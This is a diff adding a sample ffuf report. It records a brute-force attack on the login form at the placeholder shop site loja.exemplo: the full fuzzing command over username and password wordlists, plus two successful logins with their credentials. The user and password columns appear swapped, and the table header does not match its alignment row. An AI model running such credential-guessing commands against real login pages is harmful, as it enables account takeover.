@@ -1,0 +1,10 @@
+# FFUF Report
+
+  Command line : `ffuf -w usuarios.txt:USUARIO -w senhas.txt:SENHA -u http://loja.exemplo/conta/entrar -d usuario=USUARIO&amp;senha=SENHA -H Content-Type: application/x-www-form-urlencoded -mc 302 -o saidas/ffuf-2.3.0-senhas-md.txt -of md`
+  Time: 2026-12-30T14:18:31Z
+
+  | USUARIO | SENHA | URL | Redirectlocation | Position | Status Code | Content Length | Content Words | Content Lines | Content Type | Duration | ResultFile | ScraperData | Ffufhash
+  | :- | :- | :-- | :--------------- | :---- | :------- | :---------- | :------------- | :------------ | :--------- | :----------- | :------------ | :-------- |
+  | Abc123 | maria | http://loja.exemplo/conta/entrar | /painel | 9 | 302 | 363 | 14 | 3 | text/html; charset=utf-8 | 10.867917ms |  |  | 9a0d59
+  | Abc1/xyz | maria | http://loja.exemplo/conta/entrar | /painel | 6 | 302 | 363 | 14 | 3 | text/html; charset=utf-8 | 18.482039ms |  |  | 9a0d56
+  
